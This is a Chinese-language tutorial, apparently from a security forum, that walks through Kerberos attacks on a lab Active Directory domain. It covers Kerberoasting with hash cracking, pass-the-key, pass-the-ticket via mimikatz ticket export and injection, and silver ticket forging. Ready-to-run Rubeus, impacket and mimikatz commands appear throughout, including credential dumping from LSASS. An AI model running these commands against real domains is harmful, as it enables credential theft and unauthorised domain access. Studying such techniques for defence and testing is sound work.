+<font size="5">而问题就出在 TGS 返回服务票据，目标服务此时用的一个域账号来运行的，那么 TGS 在向用户返回服务票据时，用户就可以拿到这张服务票据中 hash，由于 TGS 服务票据加密算法已知，然后我们对它进行爆破，模拟加密过程，生成TGS进行比较。如果TGS相同，代表口令正确，就能获得目标服务实例的明文口令，这就是&nbsp;&nbsp;Kerberoasting 攻击。</font><br>
+<br>
+<font size="5">需要注意的是，虽然域内的任何一台主机，都可以通过查询SPN，向域内的所有服务请求TGS，然后进行暴力破解，但是对于破解出的明文，只有域用户的是可以利用的，机器账户的不能用于远程连接，所以我们的关注点主要就是在域用户下注册的SPN。</font><br>
+<strong>步骤：</strong><br>
+<br>
+<ul><li><font size="5">查询SPN，找到有价值的SPN。1.该 SPN 注册在域用户帐户( Users )下，而不是注册在域内机器账户（Computers）上、2.域用户账户的权限很高</font></li><li><font size="5">请求TGS。</font></li><li><font size="5">导出TGS。</font></li><li><font size="5">暴力破解。</font></li></ul><br>
+<font size="5">DC环境：xiaoying&nbsp;&nbsp;10.255.255.71</font><br>
+<font size="5"><br>
+</font><strong>Linux</strong><br>
+<br>
+<font size="5">为了方便测试，我们在域环境给一些目标注册 SPN：</font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111081919c21d2ffc4d5c0ad5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111081919c21d2ffc4d5c0ad5.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<br>
+<font size="5">我们可以通过受感染的 windows 主机，在域外的kali linux 上选择使用 </font><a href="https://github.com/SecureAuthCorp/impacket/blob/master/examples/GetUserSPNs.py" target="_blank"><font color="#4169e1">GetUserSPNs.py</font></a><font size="5"> 脚本在域内根据响应去查询 SPN，并将拿到的 TGS 存到给定名为 hashes.kerberoast 的文件里。</font><br>
+<font size="5">可以看到查到了注册在 Users 下的 SPN，和 hash 里的 域名 / 账户名</font><br>
+<font color="#000"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111081919ba9c3a0669e76445.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111081919ba9c3a0669e76445.png" class="size-full visible animated" width="480px"></a></div><br>
+</font></font><br>
+<font color="#000"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; ">用 hashcat 对 hash 暴力破解：</font></font><br>
+<font color="#000"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111081919c755e1d8bc9803cf.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111081919c755e1d8bc9803cf.png" class="size-full visible animated" width="480px"></a></div><br>
+</font></font><br>
+<font color="#000"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; ">拿到密码*****.net.cn：</font></font><br>
+<font color="#000"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111081919bb01ffc0c439680b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111081919bb01ffc0c439680b.png" class="size-full visible animated" width="480px"></a></div><br>
+</font></font><br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; ">用 john 爆破：</font></font><br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/21110819203809a88a8559acf3.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/21110819203809a88a8559acf3.png" class="size-full visible animated" width="480px"></a></div></font></font><br>
+<font face="-apple-system, BlinkMacSystemFont "><font color="#333333"><br>
+</font></font><strong>Windows</strong><br>
+<br>
+<font size="5">在受感染的 windows 主机上，我们同样可以使用多种工具来进行 Kerberoasting 攻击，比如 </font><a href="https://github.com/EmpireProject/Empire" target="_blank"><font color="#4169e1">Empire</font></a><font size="5"> 项目的 Rubeus 或者</font><font color="#4169e1"> </font><a href="https://twitter.com/TimMedin" target="_blank"><font color="#4169e1">Invoke-Kerberoast</font></a><font size="5">。</font><br>
+<br>
+<font size="5">第一步，windows 场景下的SPN发现：</font><br>
+<br>
+<font size="5">首先我们可以使用 windows 本地的二进制文件 setspn 工具，它可以检索用户账户与服务之间的映射。我们可以用它来添加、删除和查询SPN注册。</font><br>
+<font size="5"><div id="code3"><pre><code>setspn -Q&nbsp;&nbsp;*/*</code></pre></div></font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111081921764f7cbdf580ceab.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111081921764f7cbdf580ceab.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5">我们可以看到注册在机器账户下（Computers），和用户账户下( Users )的SPN；而 Users 下的SPN正是我们想要的。</font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111081921d36d1e965c6e0f7e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111081921d36d1e965c6e0f7e.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5">我们还可以用</font><a href="https://twitter.com/TimMedin" target="_blank"><font color="#4169e1">Tim Medin</font></a>开发的一个PowerShell脚本，它是<a href="https://github.com/nidem/kerberoast" target="_blank"><font color="#4169e1"> kerberoast </font></a>工具包的一部分，可以帮助我们查询活动目录，以发现仅与用户帐户相关联的服务。<br>
+<font size="5"><div id="code4"><pre><code>.\GetUserSPNs.ps1</code></pre></div></font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111081921fe371158b3d06c1c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111081921fe371158b3d06c1c.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5">还有一个 VBS 脚本也是这个工具的一部分，可以为我们提供相同的信息。该脚本可以通过使用本机的 Windows 二进制 cscript 从 Windows 的命令提示符执行。</font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111081953ef61e4d4ed081744.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111081953ef61e4d4ed081744.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<br>
+<font size="5">除了这些我们还可以使用</font><a href="https://github.com/PyroTek3/PowerShell-AD-Recon" target="_blank"><font color="#4169e1">PowerShell AD Recon</font></a><font size="5"> 存储库里的各种 PowerShell 脚本来执行 Kerberos 侦察，开发者 Sean Metcalf 将每个脚本绑定到一个特定的服务，具体取决于我们想要发现哪些 SPN；比如 Exchange，Microsoft SQL，Terminal等等，这里不再列举。</font><br>
+<br>
+<font size="5">接下来我们先在受感染的 windows 主机上使用 Rubeus 获取 hash：</font><br>
+<font size="5"><div id="code5"><pre><code>.\Rubeus.exe kerberoast /outfile:hashes.kerberoast</code></pre></div></font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/21110819587bcc4ac0ea645027.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/21110819587bcc4ac0ea645027.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5">hashes.kerberoast 里的 hash</font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/211108195787c2df6ae2af3dc4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/211108195787c2df6ae2af3dc4.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5">另一种在 windows 主机上实现 Kerberoast 的方法是使用同样来自 Empire 项目的 powershell 脚本 Invoke-Kerberoast，它可以直接加载到内存中：</font><br>
+<font size="5"><div id="code6"><pre><code>.\Invoke-Kerberoast.ps1 -OutputFormat hashcat | % { $_.Hash } | Out-File -Encoding ASCII hashes.</code></pre></div></font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111081959c735c1294567f844.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111081959c735c1294567f844.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; ">完成后将 hash 保存并生成一个文件，我们再拿去爆破。</font></font><br>
+<br>
+<strong><font size="6"><font color="#8b0000">4. 哈希绕过/密钥传递（PTK）</font></font></strong><br>
+<strong>在 windows 内网渗透中三种常见的攻击方法：</strong><strong><font color="#8b0000"><br>
+</font></strong><br>
+<ul><li><font size="5">pass the hash（hash传递攻击，简称pth）</font></li><li><font size="5">pass the ticket（票据传递攻击，简称ptt）</font></li><li><font size="5">pass the key（密钥传递攻击，简称ptk）</font></li></ul><font size="5"><strong><br>
+先介绍下 NTLM：</strong><br>
+<br>
+通过 <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdocs.microsoft.com%2Fen-us%2Fwindows-server%2Fsecurity%2Fkerberos%2Fntlm-overview" target="_blank"><font color="#4169e1">Microsoft 官方文档</font></a> 我们得知，NTLM是一种基于质询/应答 （Challenge/Response ）消息交换模式的认证机制，常用于工作组和域环境下的身份认证。<br>
+<br>
+<strong>NTLM 的认证过程有三步：</strong><br>
+<br>
+</font><ul><li><font size="5">协商：主要用于确认双方协议版本（NTLMv1、NTLMv2等）</font></li><li><font size="5">质询：质询/应答 （Challenge/Response）模式，用于消息交换</font></li><li><font size="5">验证：验证身份合法性，通常由 Server端或 DC完成这个过程</font></li></ul><font size="5"><strong><br>
+大致流程如下：</strong><br>
+<br>
+</font><ul><li><font size="5">客户端对密码进行哈希处理并缓存密码 hash，丢弃实际的明文密码(不存储)，然后将用户名发送到服务器，发起认证请求</font></li><li><font size="5">服务器生成一个 16字节的随机数，称为质询发送给客户端</font></li><li><font size="5">客户端使用用户密码Hash 对此质询进行加密，将结果发送给服务器</font></li><li><font size="5">服务器发送三项数据给域控制器（DC）：User name、发送给客户端的质询、从客户端接收到的加密结果</font></li></ul><ul><li><font size="5">域控制器使用 User name从 AD中检索该用户密码的 NTLM Hash，并使用此 NTLM Hash来加密该质询，然后把这个值和客户端计算的响应值加密结果进行比较。如果它们相同，则验证成功</font></li></ul><br>
+<font size="5">以上步骤中，用户的登录密码 Hash 即为 NTLM Hash，经过NTLM Hash加密的结果在网络协议中称之为 Net NTLM Hash。</font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/211108200597dcf7f685381ab9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/211108200597dcf7f685381ab9.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5">PTH 的原理就是攻击者可以直接通过 LM Hash 或者NTLM Hash 访问远程主机或服务，而不用提供明文密码，详细内容我们不在此展开，因为本系列主要是针对kerberos，所以我们这里讲 PTK。</font><br>
+<br>
+<font size="5">PTK 是在域中攻击 kerberos 协议的一种方式，可以在NTLM认证被禁止的情况下用来实现/替代类似 PTH 的功能，为了执行此攻击，我们需要目标用户帐户的 NTLM 哈希（或密码）。所以一旦获得用户哈希，就可以为该帐户请求 TGT，最后就可以访问用户帐户具有权限的任何服务或机器。</font><br>
+<br>
+<strong>Linux</strong><br>
+<br>
+<font size="5">我们在kali linux 上可以选择使用 impacket 来执行此攻击。</font><br>
+<br>
+<font size="5">首先使用 getTGT.py 脚本来请求 TGT 并将其保存为 ccache（ 当票据设置为磁盘上的文件时，标准格式和类型都将是 CCACHE 文件；这是一个简单的二进制文件格式，用于存储 Kerberos 凭据。从攻击者的角度来看，CCACHE 票据便于移动，因为它们可以被下载并加载到另一台主机上，而无需更新或验证票证，所以可以利用有效票证进行身份验证，而不需要各自的用户明文密码 ）：</font><br>
+<font size="5"><div id="code7"><pre><code>python3 getTGT.py fuckfuckfuck.com/xiaoying -hashes :********* //这里可以指定密码，哈希或aesKey</code></pre></div></font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111082006e11b8a09952b36a0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111082006e11b8a09952b36a0.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5">我这里是用的 mimikatz 来获取 NTLM，有很多其他的方法，我就不再列举了。</font><br>
+<font size="5">然后指定 KRB5CCNAME 环境变量的位置（ 如果设置了该变量，则该变量指向用于身份验证的 CCACHE 票证的位置 ）：</font><br>
+<font size="5"><div id="code8"><pre><code>export KRB5CCNAME=/root/impacket-examples/velociraptor.ccache</code></pre></div></font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111082007c850ff8b5974ecad.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111082007c850ff8b5974ecad.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5">再使用 psexec.py 脚本连接目标：</font><br>
+<font size="5"><div id="code9"><pre><code>python3 psexec.py domain/user@&lt;target name&gt; (这里的target必须是注册了SPN的) -k -no-pass</code></pre></div></font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111082008890cc384596106e9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111082008890cc384596106e9.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5">可以看到生成并使用 TGT 后，最后会启动一个 shell 。</font><br>
+<font size="5">除了 psexec.py ，我们还可以使用其他工具例如 wmiexec.py（它比 psexec.py 更加隐蔽，因为它不会上传任何二进制文件并且不启动任何服务）或 atexec.py（使用计划的任务执行代码）。</font><br>
+<font size="5">wmiexec.py ：</font><br>
+<font size="5"><div id="code10"><pre><code>wmiexec.py -k -no-pass fuckfuckfuck.com/xiaoying:******.net.cn@*****ient002.fuckfuckfuck.com ipconfig</code></pre></div></font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111082009b7be2bd19c453cb6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111082009b7be2bd19c453cb6.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<br>
+<strong>Windows</strong><br>
+<br>
+<font size="5">在受感染的 windows 主机上，我们这里选择使用 Rubeus 和 PsExec 来实现 PTK。</font><br>
+<br>
+<font size="5">先获取票据：</font><br>
+<font size="5"><div id="code11"><pre><code>.\Rubeus.exe asktgt /domain:fuckfuckfuck.com /user:xiaoying /rc4:*******0ee7522bac27eadaa6aa /ptt</code></pre></div></font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/21110820107e3c11070d4b7a95.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/21110820107e3c11070d4b7a95.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5">然后我们通过 PsExec 来连接 DC：</font><br>
+<font size="5"><div id="code12"><pre><code>.\PsExec.exe -accepteula \\*****.fuckfuckfuck.com cmd</code></pre></div></font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/21110820122a832878f6cc0118.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/21110820122a832878f6cc0118.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5">连接成功。</font><br>
+<br>
+<strong><font size="6"><font color="#8b0000">5. 票据传递 (PTT)</font></font></strong><br>
+<br>
+这种攻击类似于 hash 传递，但不是使用哈希来请求票据，而是票据本身被盗并用于验证其所有者的身份。也就是我们获取到其他用户的票据后，再以此票据去请求/连接其他目标，从而就可以达到不需要明文密码就可以访问其他用户的目的。<br>
+<br>
+<strong>Windows</strong><br>
+<br>
+当前所在主机为：xxx6699&nbsp;&nbsp;Hostname：Win10Client001，我们要连接的目标机Hostname为：Win10Client002。<br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/21110820134148abc8c19e68fa.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/21110820134148abc8c19e68fa.png" class="size-full visible animated" width="360px"></a></div></font><br>
+<font size="5">在 Windows 中，票据由负责安全的 lsass（本地安全机构子系统服务）进程处理和存储。</font><br>
+<font size="5">我们这里可以选择使用 Mimikatz 的 sekurlsa::tickets /export 命令直接从 LSASS 进程的内存中导出所有的 Kerberos 票据：</font><br>
+<font size="5"><div id="code13"><pre><code>"privilege::debug" "sekurlsa::tickets /export"<br>
+sekurlsa::tickets /export</code></pre></div></font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/21110820148094497ee6c7b3e1.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/21110820148094497ee6c7b3e1.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/211108201867fbe00f31298391.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/211108201867fbe00f31298391.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5">后缀为 .kirbi 的文件，便是在 windows 被我们导出的票据文件 ；这里解释一下这个文件格式：</font><br>
+<font size="5">因为 Windows 和 Linux 使用不同的方法来保存票据，所以在开始使用票据之前，我们得把他们根据需求互相转换，例如从 ccache（Linux 文件格式）转换为 kirbi（Mimikatz 和 Rubeus 使用的 Windows 文件格式），反之亦然。</font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111082018a600d31de912521b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111082018a600d31de912521b.png" class="size-full visible animated" width="425px"></a></div></font><br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; ">我们可以使用 </font></font><a href="https://github.com/Zer1t0/ticket_converter" target="_blank"><font color="#4169e1">ticket_converter.py</font></a><font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "> 工具在平台之间互相转换 Linux 和 Windows 的票据格式：</font></font><br>
+<font face="-apple-system, BlinkMacSystemFont, Helvetica Neue, PingFang SC, Hiragino Sans GB, Microsoft YaHei UI, Microsoft YaHei, Arial, sans-serif "><font color="#333333"><div id="code14"><pre><code>python3 ticket_converter.py xiaoying.kirbi xiaoying.ccache<br>
+//或者<br>
+python3 ticket_converter.py xiaoying.ccache xiaoying.kirbi</code></pre></div></font></font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111082019813d69d2fac078f8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111082019813d69d2fac078f8.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5">转换成功后，我们就可以将.ccache 格式的票据文件在kal inux 上使用；先将文件路径设置为 KRB5CCNAME 环境变量，再用 impacket 里的脚本去连接目标。</font><br>
+<font size="5">除了使用 mimikatz 以外，我们还可以在 powershell 中用 Rubeus dump出所有票据：</font><br>
+<div id="code15"><pre><code>./Rubeus dump</code></pre></div><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/211108202036bfb753d2ba475b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/211108202036bfb753d2ba475b.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/21110820209c398fdd687c4e7a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/21110820209c398fdd687c4e7a.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5">在执行以上其中一个动作之后，票据已经被我们成功获取。</font><br>
+拿到票据后，我们用 mimikatz 可以看到当前主机缓存内的票据的用户名和编号为 60a10000：<br>
+<font size="5"><div id="code16"><pre><code>kerberos::list</code></pre></div></font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111082020974e7063aa878f59.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111082020974e7063aa878f59.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font face="-apple-system, BlinkMacSystemFont, &amp;quot; ">然后清空缓存的票据：</font><br>
+<font face="-apple-system, BlinkMacSystemFont, Helvetica Neue, PingFang SC, Hiragino Sans GB, Microsoft YaHei UI, Microsoft YaHei, Arial, sans-serif "><font color="#333333"><div id="code17"><pre><code>kerberos::purge</code></pre></div></font></font><br>
+<font face="-apple-system, BlinkMacSystemFont, Helvetica Neue, PingFang SC, Hiragino Sans GB, Microsoft YaHei UI, Microsoft YaHei, Arial, sans-serif "><font color="#333333"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/21110820217a8e33077703bf3f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/21110820217a8e33077703bf3f.png" class="size-full visible animated" width="422px"></a></div></font></font><br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; ">接下来将目标主机的票据 40a10000 注入当前主机后，再查看一次当前缓存的票据，可以发现已经注入成功：</font></font><br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><div id="code18"><pre><code>kerberos::ptt &lt;ticket name&gt; //注入票据</code></pre></div></font></font><br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/211108202262c4f0cb90dd0fe6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/211108202262c4f0cb90dd0fe6.png" class="size-full visible animated" width="480px"></a></div></font></font><br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; ">最后可以选择使用 PsExec 连接目标。</font></font><br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><div id="code19"><pre><code>PeExec.exe -accepteula \\domain cmd</code></pre></div></font></font><br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/211108202224d832d203b0055c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/211108202224d832d203b0055c.png" class="size-full visible animated" width="480px"></a></div></font></font><br>
+<font size="5">票据传递成功。</font><br>
+<font size="5">用 Rubeus 同样可以完成 PTT 攻击；我们当前缓存的票据是刚才注入的，先将其清空：</font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/211108205724f4e9663d79d9db.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/211108205724f4e9663d79d9db.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5">用 Rubeus 重新注入：</font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111082057aa26ede4146433b1.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111082057aa26ede4146433b1.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5">连接成功：</font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111082023fda4c5dc996890a3.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111082023fda4c5dc996890a3.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5">注入用户帐户的票据后，我们就可以远程操作目标替我们执行命令。</font><br>
+<br>
+<font size="5">除此之外，PTT攻击利用得比较多的方法还有 MS14-068 漏洞，它是密钥分发中心（KDC）服务中的Windows漏洞，它允许经过身份验证的用户在其 Kerberos 票据（TGT）中插入任意PAC（表示所有用户权限的结构），该漏洞位于kdcsvc.dll域控制器的密钥分发中心(KDC)中；用户可以通过呈现具有变化的PAC的Kerberos TGT来获得票据。</font><br>
+<font size="5">造成的危害是允许域内任何一个普通用户，将自己提升至域管理员权限，微软已经给出了补丁。这里因为此文目前篇幅已经很长了，就不展示利用过程了。</font><br>
+<br>
+<strong><font size="6"><font color="#8b0000">6. 白银票据（ Silver Ticket ）</font></font></strong><br>
+<br>
+<strong>黄金票据（Golden ticket）、白银票据（ Silver Ticket ）是域内常用的两种票据攻击方式，这里大致讲一下金票与银票在域内的区别：</strong><strong><font color="#8b0000"><br>
+</font></strong><br>
+<ul><li><font size="5">Silver Ticket（白银票据）不同与 Golden Ticket。Silver Ticket 的利用过程是伪造 TGS，通过已知的授权服务密码生成一张可以访问该服务的 TGT。因为在票据生成过程中不需要使用 KDC，所以可以绕过域控制器，很少留下日志，而 Golden Ticket 在利用过程中需要由 KDC 颁发 TGT，并且在生成伪造的 TGT 的 20分钟内，TGS 不会对该 TGT 的真伪进行校验。</font></li><li><font size="5">Silver Ticket（白银票据）依赖于服务账号的密码散列值，这不同于 Golden Ticket 利用需要使用 krbtgt 账号的密码哈希值，因此更加隐蔽。</font></li><li><font size="5">Golden Ticket 使用 krbtgt 账号密码的哈希值，利用伪造高权限的 TGT 向 KDC 要求颁发拥有任意服务访问权限的票据，从而获取域控制器权限。</font></li><li><font size="5">Silver Ticket（白银票据）会通过相应的服务账号来伪造 TGS，例如：LDAP、MSSQL、WinRM、DNS、CIFS 等，范围有限，只能获取对应服务权限。</font></li><li><font size="5">Golden Ticket 是由 krbtgt 账号加密的，而 Silver Ticket（白银票据）是由特定服务账号加密的。</font></li><li><font size="5">金票的特点是不需要与AS进行交互，但需要用户krbtgt的HASH；银票的特点是不需要与 KDC 进行交互，但代价是伪造的时候需要服务的 NTLM hash。</font></li></ul><font size="5"><strong><br>
+制作/伪造一张银票，我们需要以下信息：</strong><br>
+<br>
+</font><ul><li><font size="5">域名</font></li><li><font size="5">域 SID</font></li><li><font size="5">目标服务器的 FQDN（ 全称域名 ）</font></li><li><font size="5">可利用的服务</font></li><li><font size="5">服务账号的NTLM Hash</font></li><li><font size="5">要伪造的用户名（自定义）</font></li></ul><strong><br>
+Windows</strong><br>
+<br>
+<font size="5">收集我们需要的信息：</font><br>
+<br>
+<font size="5">当前本机的域名：fuckfuckfuck.com 计算机名：Win10Client001</font><br>
+<font size="5"><div id="code20"><pre><code>net config workstation</code></pre></div></font><br>
+<font face="-apple-system, BlinkMacSystemFont, Helvetica Neue, PingFang SC, Hiragino Sans GB, Microsoft YaHei UI, Microsoft YaHei, Arial, sans-serif "><font color="#333333"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/21110820291d1c0778fca862ae.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/21110820291d1c0778fca862ae.png" class="size-full visible animated" width="480px"></a></div></font></font><br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; ">再用 wmic useraccount get name,sid 可以看到所有用户的 SID：</font></font><br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><div id="code21"><pre><code>wmic useraccount get name,sid</code></pre></div></font></font><br>
+<font face="-apple-system, BlinkMacSystemFont, Helvetica Neue, PingFang SC, Hiragino Sans GB, Microsoft YaHei UI, Microsoft YaHei, Arial, sans-serif "><font color="#333333"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111082029dc3a9a6f885e7bec.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111082029dc3a9a6f885e7bec.png" class="size-full visible animated" width="480px"></a></div><br>
+</font></font><br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; ">然后我们到另一台拥有域管理员权限的域服务账户（ Win10Client002 ）上获取 NTLM ：</font></font><br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><div id="code22"><pre><code>"sekurlsa::logonpasswords"</code></pre></div></font></font><br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111082030b4daf976064d4205.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111082030b4daf976064d4205.png" class="size-full visible animated" width="480px"></a></div></font></font><br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; ">回到Win10Client001上，然后清空票据缓存：</font></font><br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111082031c890f007618b8c64.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111082031c890f007618b8c64.png" class="size-full visible animated" width="480px"></a></div><br>
+</font></font><br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; ">用得到的信息制作/伪造一张白银票据：</font></font><br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><div id="code23"><pre><code>kerberos::golden /domain:fuckfuckfuck.com /sid:S-1-5-21-2122058825-1058390281-3825209234-1646 /target:Win10Client002.fuckfuckfuck.com /service:Apache /rc4:1802b0f80f63ec1fb6f57ffec1ed3635 /user:daxiao</code></pre></div></font></font><br>
